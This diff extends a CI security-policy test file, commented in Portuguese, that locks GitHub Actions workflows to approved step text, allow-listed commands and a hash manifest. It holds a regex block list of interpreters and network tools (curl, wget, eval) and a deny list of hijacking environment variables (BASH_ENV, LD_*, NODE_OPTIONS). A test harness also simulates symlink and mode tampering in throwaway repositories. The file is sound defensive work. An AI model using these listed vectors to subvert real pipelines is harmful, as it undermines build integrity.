@@ -52,6 +52,7 @@ import subprocess
 import re
 import sys
 import tokenize
+import hashlib
 import json
 import tempfile
 
@@ -369,6 +370,7 @@ def run_all():
     agregador_ci(cj)
     politica_28(cj, {f: load(f) for f in sorted(os.listdir(WF)) if f.endswith((".yml", ".yaml"))})
     interpretador_confiavel_28()
+    portao_arvore_29()
     for nj in CI_JOBS:
         ct = cj[nj]
         check(f"ci/{nj}: checkout sem credencial salva", checkout_ok(ct))
@@ -475,6 +477,7 @@ def run_all():
     if not os.environ.get("NEXO_SEM_AUTOTESTE_POLITICA"):
         autoteste_sem_comentarios()
         mutacoes_28()
+        mutacoes_29()
     print(f"\n{passed} passaram, {failed} falharam")
     return failed
 
@@ -789,6 +792,148 @@ def palavras_de_comando(linha):
     return cmds
 
 
+# ---------------------------------------------------------------------------------------------------------------
+# 29ª etapa (A28-01 e A28-02): o texto aprovado de origem, portão e checkout; estrutura, env e execuções por lista
+# positiva; manifesto que congela os cinco workflows. O ci.yml vem do contexto do PR: estas regras valem pela versão da
+# main (guardiões) e pela revisão do dono — ver "Limite de confiança do workflow" em docs/seguranca/protecao-estrutural.md.
+CHECKOUT_CI = {'uses': 'actions/checkout@11d5960a326750d5838078e36cf38b85af677262', 'with': {'persist-credentials': False, 'fetch-depth': 0}}
+ORIGEM_NOME = 'Origem confiável (commit da main)'
+ORIGEM_RUN = 'set -euo pipefail\ncase "$GITHUB_EVENT_NAME" in\n  pull_request) SHA=$(git rev-parse HEAD^1) ;;\n  push) SHA=$(git rev-parse HEAD) ;;\n  *) git fetch -q --no-tags origin main; SHA=$(git rev-parse FETCH_HEAD) ;;\nesac\nREF="${GITHUB_HEAD_REF:-$GITHUB_REF_NAME}"\nORIGEM=pessoa; case "$REF" in autofix/*|revert/*) ORIGEM=agente ;; esac\nCONFERIR=""\nif [ "$GITHUB_EVENT_NAME" != push ]; then\n  REMOTA=$(git ls-remote origin refs/heads/main | cut -f1)\n  [ "$REMOTA" = "$SHA" ] || { echo "::error::a main remota ($REMOTA) não é a referência desta execução ($SHA): atualize a branch e rode de novo"; exit 1; }\n  if [ "$ORIGEM" = agente ]; then git merge-base --is-ancestor "$SHA" HEAD || { echo "::error::a branch do agente não parte da main atual"; exit 1; }; fi\n  CONFERIR="--conferir-main origin"\nfi\necho "sha=$SHA" >> "$GITHUB_OUTPUT"; echo "origem=$ORIGEM" >> "$GITHUB_OUTPUT"; echo "conferir=$CONFERIR" >> "$GITHUB_OUTPUT"\necho "referência confiável: $SHA ($ORIGEM)"\n'
+PORTAO_ENV = {"SHA": "${{ steps.origem.outputs.sha }}"}
+PORTAO_RUN = 'set -euo pipefail\n[[ "$SHA" =~ ^[0-9a-f]{40}$ ]] || { echo "::error::SHA confiável inválido: $SHA"; exit 1; }\n# 29ª etapa (A28-04): a área de confiança é comparada pelos registros da árvore do git (caminho, tipo, modo e\n# objeto), não pelo conteúdo resolvido; link simbólico ou submódulo nela reprova, na referência, no commit\n# testado e no disco; e o disco precisa ser exatamente o commit testado (nada modificado, novo ou ignorado).\nARV_REF=$(git ls-tree -r -t --full-tree "$SHA" -- tests/seguranca .github)\nARV_TESTADA=$(git ls-tree -r -t --full-tree HEAD -- tests/seguranca .github)\nif printf \'%s\\n\' "$ARV_REF" "$ARV_TESTADA" | grep -qE \'^(120000|160000) \'; then\n  echo "::error::link simbólico ou submódulo na área de confiança (tests/seguranca ou .github)"; exit 1\nfi\nif [ -n "$(find tests/seguranca .github -type l -print -quit 2>/dev/null)" ]; then\n  echo "::error::link simbólico na área de confiança, no disco"; exit 1\nfi\n# Área de confiança extraída do commit confiável (por SHA) e conferida blob a blob com o git\nrm -rf .confiavel && mkdir .confiavel\ngit archive "$SHA" tests/seguranca .github | tar -x -C .confiavel\nESPERADO=$(git ls-tree -r "$SHA" -- tests/seguranca .github | awk \'{print $3}\' | sort | sha256sum)\nOBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)\n[ "$ESPERADO" = "$OBTIDO" ] || { echo "::error::a cópia da área de confiança não confere com o commit $SHA"; exit 1; }\nAGENTE=false; [ "${{ steps.origem.outputs.origem }}" = agente ] && AGENTE=true\nMUDOU=false\n[ "$ARV_REF" = "$ARV_TESTADA" ] || MUDOU=true\n[ -z "$(git status --porcelain --untracked-files=all --ignored=matching -- tests/seguranca .github)" ] || MUDOU=true\ndiff -rq tests/seguranca .confiavel/tests/seguranca >/dev/null 2>&1 || MUDOU=true\ndiff -rq .github .confiavel/.github >/dev/null 2>&1 || MUDOU=true\nif [ "$MUDOU" = true ] && [ "$AGENTE" = true ]; then\n  echo "::error::a branch do agente difere da main na área de confiança (tests/seguranca ou .github)"; exit 1\nfi\nif [ ! -d .confiavel/tests/seguranca ]; then\n  echo "::warning::a main ainda não tem testes guardiões (PR que os implanta): usando os da branch"\nelse\n  if [ "$MUDOU" = true ]; then\n    echo "::notice::PR de pessoa que muda a área de confiança: roda os guardiões da main e os da branch"\n    cp -a tests/seguranca /tmp/guardioes-da-branch\n    echo "proprios=sim" >> "$GITHUB_OUTPUT"\n  fi\n  rm -rf tests/seguranca && cp -a .confiavel/tests/seguranca tests/seguranca\n  echo "guardiões restaurados da main"\nfi\nrm -rf .confiavel\n'
+TOPO_CI = {"name", True, "permissions", "env", "jobs"}
+ENV_CI = {"PY": PY_DO_WORKFLOW}
+CHAVES_JOB_CI = {"tipos": {"permissions", "runs-on", "steps", "timeout-minutes"}, "testes": {"if", "needs", "permissions", "runs-on", "steps", "timeout-minutes"}}
+CHAVES_PASSO = {"name", "id", "run", "uses", "with", "env", "if", "timeout-minutes", "continue-on-error"}
+ENV_PASSOS_CI = {'tipos|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'tipos|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'guardioes-base|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'guardioes-base|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'guardioes-base|Testes guardiões (versão da main)': ['SHA'], 'guardioes-nivel1|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'guardioes-nivel1|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'guardioes-nivel1|Testes guardiões (versão da main)': ['SHA'], 'guardioes-a14|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'guardioes-a14|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'guardioes-a14|Testes guardiões (versão da main)': ['SHA'], 'isolado|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'isolado|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'isolado|Testes isolados (camadas A, B e C)': ['CONFERIR', 'HEAD_SHA', 'LIBERACAO_TOKEN', 'ORIGEM', 'PR', 'REPO', 'SHA'], 'pg17|Guardiões vêm da main (o código testado não consegue trocá-los)': ['SHA'], 'pg17|Conferir o interpretador (A12-04), pelo script do commit confiável': ['ORIGEM', 'SHA'], 'testes|Resultado de todos os jobs obrigatórios': ['R_GUARDIOES_A14', 'R_GUARDIOES_BASE', 'R_GUARDIOES_NIVEL1', 'R_ISOLADO', 'R_PG17', 'R_TIPOS']}
+# comandos (palavras em posição de comando, também dentro de $( )) que o ci.yml usa; nenhum outro
+COMANDOS_CI = {'case', 'node', '*', '/usr/bin/sha256sum', '/usr/bin/mkdir', 'cut', '1', 'exit', 'revert/*', '/usr/bin/id', 'cp', 'command', 'done', 'diff', 'echo', 'for', 'grep', 'find', 'git', 'mkdir', 'xargs', '[', 'cd', 'set', 'mktemp', 'sha256sum', 'fi', 'rm', 'awk', '/usr/bin/mktemp', 'tar', 'npm', 'push', 'sort', '$PY', '/usr/bin/curl', '/usr/bin/sudo', 'trap', 'bash', 'pull_request', 'esac', 'printf', '[['}
+# toda linha que chama interpretador, executa arquivo ou monta comando: exatamente estas, por job (executável,
+# argumentos, posição e contexto fixados pela igualdade da linha)
+EXECUCOES_CI = {'tipos': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', 'npm run typecheck', 'npm run lint'], 'guardioes-base': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-main.json $BASE politica_test.py:base validate_patch_test.py workflow_policy_test.py publicar_test.py migration_ops_test.mjs', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-branch.json politica_test.py:base validate_patch_test.py workflow_policy_test.py publicar_test.py migration_ops_test.mjs', '/usr/bin/mkdir -p /tmp/nexo-pyyaml && /usr/bin/curl -fsSL --proto "=https" --retry 3 -o /tmp/nexo-pyyaml/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl "https://files.pythonhosted.org/packages/04/24/b7721e4845c2f162d26f50521b825fb061bc0a5afcf9a386840f23ea19fa/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl"'], 'guardioes-nivel1': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-main.json $BASE politica_test.py:nivel1', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-branch.json politica_test.py:nivel1', '/usr/bin/mkdir -p /tmp/nexo-pyyaml && /usr/bin/curl -fsSL --proto "=https" --retry 3 -o /tmp/nexo-pyyaml/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl "https://files.pythonhosted.org/packages/04/24/b7721e4845c2f162d26f50521b825fb061bc0a5afcf9a386840f23ea19fa/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl"'], 'guardioes-a14': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-main.json $BASE politica_test.py:a14', '$PY .github/ops/executar_testes.py guardioes /tmp/camada-host-branch.json politica_test.py:a14', '/usr/bin/mkdir -p /tmp/nexo-pyyaml && /usr/bin/curl -fsSL --proto "=https" --retry 3 -o /tmp/nexo-pyyaml/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl "https://files.pythonhosted.org/packages/04/24/b7721e4845c2f162d26f50521b825fb061bc0a5afcf9a386840f23ea19fa/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl"'], 'isolado': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', 'GH_TOKEN="$LIBERACAO_TOKEN" SHA_CONFIAVEL="$SHA" $PY .github/ops/liberar_integridade.py /tmp/camada-isolada.json', '/usr/bin/mkdir -p /tmp/nexo-pyyaml && /usr/bin/curl -fsSL --proto "=https" --retry 3 -o /tmp/nexo-pyyaml/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl "https://files.pythonhosted.org/packages/04/24/b7721e4845c2f162d26f50521b825fb061bc0a5afcf9a386840f23ea19fa/PyYAML-6.0.2-cp313-cp313-manylinux_2_17_x86_64.manylinux2014_x86_64.whl"'], 'pg17': ['OBTIDO=$(cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum)', 'cd .confiavel && find tests/seguranca .github -type f -print0 | xargs -0 git hash-object | sort | sha256sum', 'bash "$T/conferir_interpretador.sh"', '$PY .github/ops/executar_testes.py conferir-node-host /tmp/node-host.json', 'npm ci --ignore-scripts --no-audit --no-fund', '(cd "$PGI" && npm ci --ignore-scripts --no-audit --no-fund >/dev/null)', 'node .github/ops/pg17/ligar.mjs "$PGI/node_modules/@embedded-postgres/linux-x64"', 'command -v node', 'REF=$($PY -c \'import json; print(json.load(open(".github/ops/node-referencia.json"))["sha256_binario"]["linux-x64"])\')', '$PY -c \'import json; print(json.load(open(".github/ops/node-referencia.json"))["sha256_binario"]["linux-x64"])\'', 'bash .github/ops/pg17/rodar.sh "$PGI/node_modules" "$PGI/node"', '$PY tests/seguranca/pg17_test.py "$PGI/node_modules" "$PGI/node"']}
+RX_EXECUCAO = re.compile(r"^(?:bash|sh|dash|zsh|ksh|\$PY|node|npm|npx|python[\d.]*|/usr/bin/python[\d.]*|perl|ruby|php|command|env|/usr/bin/env|xargs|exec|eval|source|\.|busybox|timeout|nohup|nice|stdbuf|setsid|script|expect|make|gh|curl|/usr/bin/curl|wget)$")
+# variáveis que mudam o que o shell, o git, o node ou o Python executam: proibidas em qualquer nível de qualquer workflow
+ENV_PERIGOSO = re.compile(r"^(?:BASH_ENV|ENV|BASH_FUNC_.*|SHELLOPTS|BASHOPTS|PROMPT_COMMAND|PS4|IFS|CDPATH|PATH|LD_\w*|GIT_\w*|NODE_OPTIONS|NODE_PATH|NODE_\w*|NPM_CONFIG_\w*|npm_config_\w*|PYTHON\w*|PERL\w*|RUBY\w*|GCONV_PATH|HOSTALIASES|LOCPATH|MALLOC_\w*|TMPDIR|HOME|XDG_\w*|SSH_\w*|GNUPGHOME|EDITOR|VISUAL|PAGER|GIT_ASKPASS|SSH_ASKPASS|SUDO_ASKPASS)$", re.I)
+MANIFESTO = os.path.join(os.path.dirname(os.path.abspath(__file__)), "workflows-aprovados.json")
+
+
+def _canon(x):
+    return hashlib.sha256(json.dumps(x, sort_keys=True, ensure_ascii=False, default=str).encode()).hexdigest()
+
+
+def manifesto_de(wfs):
+    """O que cada workflow é, por hash canônico: o nível do workflow (sem os jobs), cada job (sem os passos) e cada passo."""
+    m = {}
+    for f, y in sorted(wfs.items()):
+        y = y or {}
+        jobs = {}
+        for nj, j in (y.get("jobs") or {}).items():
+            jobs[nj] = {"job": _canon({k: v for k, v in j.items() if k != "steps"}),
+                        "passos": [[str(x.get("name") or x.get("uses") or (x.get("run") or "").split("\n")[0])[:90], _canon(x)] for x in j.get("steps", []) or []]}
+        m[f] = {"workflow": _canon({str(k): v for k, v in y.items() if k != "jobs"}), "jobs": jobs}
+    return m
+
+
+def problemas_manifesto(wfs):
+    try:
+        aprovado = json.load(open(MANIFESTO, encoding="utf-8"))
+    except (OSError, ValueError) as e:
+        return [f"manifesto dos workflows ilegível: {e}"]
+    atual = manifesto_de(wfs)
+    probs = []
+    for f in sorted(set(aprovado) | set(atual)):
+        a, b = aprovado.get(f), atual.get(f)
+        if a is None or b is None:
+            probs.append(f"{f}: workflow {'novo' if a is None else 'removido'} fora do manifesto")
+            continue
+        if a["workflow"] != b["workflow"]:
+            probs.append(f"{f}: nível do workflow (on, env, permissions, defaults, concurrency…) diferente do aprovado")
+        for nj in sorted(set(a["jobs"]) | set(b["jobs"])):
+            ja, jb = a["jobs"].get(nj), b["jobs"].get(nj)
+            if ja is None or jb is None:
+                probs.append(f"{f}/{nj}: job {'novo' if ja is None else 'removido'} fora do manifesto")
+                continue
+            if ja["job"] != jb["job"]:
+                probs.append(f"{f}/{nj}: configuração do job (runs-on, env, container, services, defaults, needs…) diferente da aprovada")
+            if ja["passos"] != jb["passos"]:
+                dif = [i for i in range(max(len(ja["passos"]), len(jb["passos"]))) if ja["passos"][i:i + 1] != jb["passos"][i:i + 1]]
+                probs.append(f"{f}/{nj}: passos diferentes dos aprovados (posições {dif[:5]})")
+    return probs
+
+
+def problemas_estrutura(wfs):
+    """Nível do workflow, job e passo por lista positiva no ci.yml; em todos os workflows, nada de defaults, container,
+    services, shell de passo, env perigoso nem gravação em GITHUB_ENV/GITHUB_PATH fora do que já existe."""
+    probs = []
+    for f, y in wfs.items():
+        y = y or {}
+        if "defaults" in y:
+            probs.append(f"{f}: defaults no nível do workflow")
+        for k in (y.get("env") or {}):
+            if ENV_PERIGOSO.match(str(k)):
+                probs.append(f"{f}: env perigoso no workflow: {k}")
+        for nj, j in (y.get("jobs") or {}).items():
+            for chave in ("defaults", "container", "services", "uses", "strategy"):
+                if chave in j:
+                    probs.append(f"{f}/{nj}: {chave} no job")
+            if j.get("runs-on") != "ubuntu-latest":
+                probs.append(f"{f}/{nj}: runs-on diferente de ubuntu-latest")
+            for k in (j.get("env") or {}):
+                if ENV_PERIGOSO.match(str(k)):
+                    probs.append(f"{f}/{nj}: env perigoso no job: {k}")
+            for x in j.get("steps", []) or []:
+                if "shell" in x:
+                    probs.append(f"{f}/{nj}: shell próprio num passo ({x.get('shell')})")
+                if set(x) - CHAVES_PASSO:
+                    probs.append(f"{f}/{nj}: chave de passo fora da lista: {sorted(set(map(str, x)) - CHAVES_PASSO)}")
+                for k in (x.get("env") or {}):
+                    if ENV_PERIGOSO.match(str(k)):
+                        probs.append(f"{f}/{nj}: env perigoso num passo: {k}")
+                for l in linhas_logicas(x):
+                    if re.search(r"GITHUB_ENV|GITHUB_PATH", l) and f == "ci.yml":
+                        probs.append(f"ci.yml/{nj}: grava em GITHUB_ENV/GITHUB_PATH")
+    ci = wfs.get("ci.yml") or {}
+    if set(ci) != TOPO_CI:
+        probs.append(f"ci.yml: chaves do topo fora da lista: {sorted(map(str, ci))}")
+    if (ci.get("env") or {}) != ENV_CI:
+        probs.append("ci.yml: env do workflow diferente do aprovado (só PY)")
+    for nj, j in (ci.get("jobs") or {}).items():
+        if set(j) != CHAVES_JOB_CI.get(nj, CHAVES_JOB_CI["tipos"]):
+            probs.append(f"ci.yml/{nj}: chaves do job fora da lista: {sorted(map(str, j))}")
+        for x in j.get("steps", []) or []:
+            if "actions/checkout@" in str(x.get("uses", "")) and x != CHECKOUT_CI:
+                probs.append(f"ci.yml/{nj}: checkout diferente do aprovado (with: só persist-credentials false e fetch-depth 0)")
+            chave = f"{nj}|{x.get('name')}"
+            if sorted(x.get("env") or {}) != ENV_PASSOS_CI.get(chave, []):
+                probs.append(f"ci.yml/{nj}: env do passo {x.get('name')!r} fora da lista positiva: {sorted(x.get('env') or {})}")
+    return probs
+
+
+def problemas_execucao_ci(ci):
+    """No ci.yml: só os comandos de COMANDOS_CI; toda linha que chama interpretador, executa arquivo, roda comando por
+    caminho ou monta comando precisa estar em EXECUCOES_CI do próprio job; git sem -c, config, alias ou exec-path."""
+    probs = []
+    for nj, j in (ci.get("jobs") or {}).items():
+        permitidas = EXECUCOES_CI.get(nj, [])
+        for x in j.get("steps", []) or []:
+            for l in linhas_logicas(x):
+                for alvo in [l] + substituicoes(l):
+                    cmds = palavras_de_comando(alvo)
+                    if cmds is None:
+                        probs.append(f"{nj}: linha que não se deixa analisar: {alvo[:70]}")
+                        continue
+                    fora = [c for c in cmds if c not in COMANDOS_CI]
+                    if fora:
+                        probs.append(f"{nj}: comando fora da lista positiva {fora[:3]}: {alvo[:70]}")
+                    if any(RX_EXECUCAO.match(c) or not re.fullmatch(r"[A-Za-z_\[][\w\[\]-]*|/usr/bin/[\w-]+|\*|1|pull_request|push|revert/\*", c) for c in cmds) \
+                       and alvo not in permitidas and not alvo.startswith(("/usr/bin/sudo -n ", "trap '/usr/bin/sudo -n ")):
+                        probs.append(f"{nj}: execução fora da lista positiva: {alvo[:90]}")
+                    if re.search(r"\bgit\b(?:\s+-\S+)*\s+(?:-c\b|config\b|--exec-path|--config-env|-C\b)|\balias\.", alvo):
+                        probs.append(f"{nj}: git com configuração na linha de comando: {alvo[:70]}")
+    return probs
+
+
+
 def problemas_portao(cj):
     """Ordem obrigatória em todo job que executa algo da branch: checkout → origem confiável → portão → [disco de volta
     ao commit testado, em tipos, isolado e pg17] → interpretador conferido pelo script do commit confiável → setup-node e o
@@ -799,6 +944,13 @@ def problemas_portao(cj):
     if len(ref) < 4:
         return ["guardioes-base sem os passos de referência"]
     orig, port = ref[1], ref[2]
+    # 29ª etapa (A28-02): o texto aprovado, não só "igual entre os jobs"
+    if ref[0] != CHECKOUT_CI:
+        probs.append("checkout diferente do aprovado")
+    if orig != {"name": ORIGEM_NOME, "id": "origem", "run": ORIGEM_RUN}:
+        probs.append("origem confiável diferente do texto aprovado (ORIGEM_RUN)")
+    if port != {"name": PASSO_PORTAO, "id": "guardioes", "env": PORTAO_ENV, "run": PORTAO_RUN}:
+        probs.append("portão diferente do texto aprovado (PORTAO_RUN)")
     if orig.get("id") != "origem" or set(orig) != {"name", "id", "run"} or EXECUTA_ARQUIVO.search(codigo_shell(run_de(orig))):
         probs.append("origem de referência: precisa ser só código inline (sem executar arquivo do repositório)")
     if port.get("name") != PASSO_PORTAO or port.get("id") != "guardioes" or EXECUTA_ARQUIVO.search(codigo_shell(run_de(port))):
@@ -927,6 +1079,15 @@ def politica_28(cj, wfs):
     check("A27-04: o ci.yml não monta nem executa comando dinamicamente (eval, shell -c, base64, escapes, comando por variável…)", not p, str(p))
     p = problemas_artefatos(wfs)
     check("A27-04: nenhum artefato no ci.yml; nos demais workflows só os da lista positiva exata (ação fixada e nome)", not p, str(p))
+    p = problemas_estrutura(wfs)
+    check("A28-02: estrutura por lista positiva (topo, jobs, passos, checkout, env) e nada de defaults, container, services, "
+          "shell de passo ou env perigoso (BASH_ENV, GIT_*, NODE_OPTIONS…) em nenhum workflow", not p, str(p))
+    p = problemas_execucao_ci(wfs.get("ci.yml") or {})
+    check("A28-01: no ci.yml só os comandos aprovados, e toda execução de interpretador, arquivo ou comando montado é uma "
+          "linha exata da lista positiva do job", not p, str(p))
+    p = problemas_manifesto(wfs)
+    check("A28-01/A28-02: os cinco workflows são exatamente os aprovados (manifesto por hash: nível do workflow, cada job e "
+          "cada passo, inclusive os ops-*)", not p, str(p))
 
 
 def interpretador_confiavel_28():
@@ -1173,6 +1334,241 @@ def mutacoes_28():
             shutil.rmtree(d, ignore_errors=True)
 
 
+def portao_arvore_29():
+    """29ª etapa (A28-04): o texto aprovado do portão (o mesmo nos seis jobs) executado num repositório descartável. A
+    área de confiança é comparada pelos registros da árvore do git: link simbólico, troca de modo, troca de tipo,
+    caminho novo, conteúdo alterado, remoção e sujeira no disco fazem a branch do agente reprovar; link simbólico
+    reprova também para pessoa; sem diferença o agente passa."""
+    import shutil
+    import tempfile
+    print("# 29ª etapa (A28-04): o portão compara a árvore do git (texto aprovado executado)")
+    base = tempfile.mkdtemp(prefix="portao29-")
+    amb = {"PATH": "/usr/bin:/bin", "HOME": base, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t", "GIT_COMMITTER_NAME": "t",
+           "GIT_COMMITTER_EMAIL": "t@t", "GIT_CONFIG_NOSYSTEM": "1"}
+
+    def git(*a, cwd):
+        return subprocess.run(["git", "-c", "safe.directory=*", "-c", "commit.gpgsign=false", *a], cwd=cwd, capture_output=True, text=True,
+                              env=amb, check=True).stdout.strip()
+
+    def repo(mutacao=None, no_disco=None):
+        r = tempfile.mkdtemp(prefix="r-", dir=base)
+        git("init", "-q", "-b", "main", cwd=r)
+        for c, t in (("tests/seguranca/a.py", "A = 1\n"), ("tests/seguranca/b.json", "{}\n"), (".github/ops/x.py", "X = 1\n"),
+                     (".github/ops/y.sh", "echo y\n"), (".github/workflows/ci.yml", "name: t\n"), ("src/app.ts", "export {}\n")):
+            os.makedirs(os.path.dirname(os.path.join(r, c)), exist_ok=True)
+            open(os.path.join(r, c), "w").write(t)
+        os.chmod(os.path.join(r, ".github/ops/y.sh"), 0o755)
+        git("add", "-A", cwd=r)
+        git("commit", "-qm", "main", cwd=r)
+        ref = git("rev-parse", "HEAD", cwd=r)
+        if mutacao:
+            mutacao(r)
+            git("add", "-A", cwd=r)
+        git("commit", "-q", "--allow-empty", "-m", "branch", cwd=r)
+        if no_disco:
+            no_disco(r)
+        return r, ref
+
+    def rodar(r, ref, origem):
+        saida = os.path.join(base, f"out-{os.path.basename(r)}-{origem}")
+        open(saida, "w").close()
+        # o caminho fixo da CI (/tmp/guardioes-da-branch, um runner novo por job) vira uma pasta própria de cada caso
+        copia = os.path.join(base, f"branch-{os.path.basename(r)}-{origem}")
+        run = PORTAO_RUN.replace("${{ steps.origem.outputs.origem }}", origem).replace("/tmp/guardioes-da-branch", copia)
+        res = subprocess.run(["/bin/bash", "-c", run], cwd=r, capture_output=True, text=True, timeout=60, env={**amb, "SHA": ref, "GITHUB_OUTPUT": saida})
+        return res.returncode, open(saida).read(), res.stdout + res.stderr
+
+    def link(r):
+        os.remove(os.path.join(r, "tests/seguranca/a.py"))
+        os.symlink("../../src/app.ts", os.path.join(r, "tests/seguranca/a.py"))
+
+    def link_pasta(r):
+        shutil.rmtree(os.path.join(r, "tests/seguranca"))
+        os.makedirs(os.path.join(r, "outra"), exist_ok=True)
+        open(os.path.join(r, "outra", "a.py"), "w").write("A = 1\n")
+        open(os.path.join(r, "outra", "b.json"), "w").write("{}\n")
+        os.symlink("../outra", os.path.join(r, "tests/seguranca"))
+
+    def modo(r):
+        os.chmod(os.path.join(r, "tests/seguranca/a.py"), 0o755)
+
+    def modo_tira(r):
+        os.chmod(os.path.join(r, ".github/ops/y.sh"), 0o644)
+
+    def tipo(r):
+        os.remove(os.path.join(r, "tests/seguranca/b.json"))
+        os.makedirs(os.path.join(r, "tests/seguranca/b.json"))
+        open(os.path.join(r, "tests/seguranca/b.json", "c"), "w").write("{}\n")
+
+    def novo(r):
+        open(os.path.join(r, ".github/ops/novo.py"), "w").write("N = 1\n")
+
+    def conteudo(r):
+        open(os.path.join(r, ".github/ops/x.py"), "w").write("X = 2\n")
+
+    def remove(r):
+        os.remove(os.path.join(r, "tests/seguranca/b.json"))
+
+    def disco_novo(r):
+        open(os.path.join(r, "tests/seguranca/solto.py"), "w").write("S = 1\n")
+
+    def disco_modificado(r):
+        open(os.path.join(r, ".github/ops/x.py"), "w").write("X = 3\n")
+
+    def disco_modo(r):
+        os.chmod(os.path.join(r, ".github/ops/x.py"), 0o755)
+
+    def disco_link(r):
+        os.symlink("../../src/app.ts", os.path.join(r, ".github/ops/l.py"))
+    try:
+        r, ref = repo()
+        rc, out, log = rodar(r, ref, "agente")
+        check("29ª portão: sem diferença na área de confiança, a branch do agente passa (controle)", rc == 0 and "proprios=sim" not in out, log[-200:])
+        casos = [("arquivo trocado por link simbólico", link, None, True), ("pasta da área de confiança trocada por link simbólico", link_pasta, None, True),
+                 ("modo 100644 → 100755", modo, None, False), ("modo 100755 → 100644", modo_tira, None, False),
+                 ("tipo de entrada trocado (arquivo → pasta)", tipo, None, False), ("caminho novo inesperado", novo, None, False),
+                 ("conteúdo alterado", conteudo, None, False), ("elemento removido", remove, None, False),
+                 ("arquivo solto no disco (não está no commit)", None, disco_novo, False), ("arquivo modificado no disco", None, disco_modificado, False),
+                 ("modo trocado só no disco", None, disco_modo, False), ("link simbólico só no disco", None, disco_link, True)]
+        for nome, mut, disco, link_ in casos:
+            r, ref = repo(mut, disco)
+            rc_a, out_a, log_a = rodar(r, ref, "agente")
+            check(f"29ª portão: {nome} → a branch do agente reprova", rc_a != 0, log_a[-200:])
+            r, ref = repo(mut, disco)
+            rc_p, out_p, log_p = rodar(r, ref, "pessoa")
+            if link_:
+                check(f"29ª portão: {nome} → reprova também para PR de pessoa", rc_p != 0 and "link simbólico" in log_p, log_p[-200:])
+            else:
+                check(f"29ª portão: {nome} → PR de pessoa segue com os guardiões da main e os da branch (proprios=sim)", rc_p == 0 and "proprios=sim" in out_p, log_p[-200:])
+    finally:
+        shutil.rmtree(base, ignore_errors=True)
+
+
+def mutacoes_29():
+    """29ª etapa: cada família de contorno da 28ª auditoria (A28-01, A28-02), aplicada a uma cópia dos workflows reais,
+    reprova; os workflows reais passam."""
+    import copy
+    print("# 29ª etapa: mutações de A28-01 (execução e sudo) e A28-02 (origem, portão, checkout, env)")
+    base = {f: load(f) for f in sorted(os.listdir(WF)) if f.endswith((".yml", ".yaml"))}
+
+    def problemas(w):
+        return (problemas_portao(w["ci.yml"]["jobs"]) + problemas_sudo(w) + problemas_dinamicos(w["ci.yml"]) + problemas_artefatos(w)
+                + problemas_estrutura(w) + problemas_execucao_ci(w["ci.yml"]) + problemas_manifesto(w))
+    check("29ª: os workflows reais passam em todas as regras (ponto de partida)", not problemas(base), str(problemas(base))[:300])
+
+    def com(fn):
+        w = copy.deepcopy(base)
+        fn(w)
+        return w
+
+    def passo(job, nome_parte):
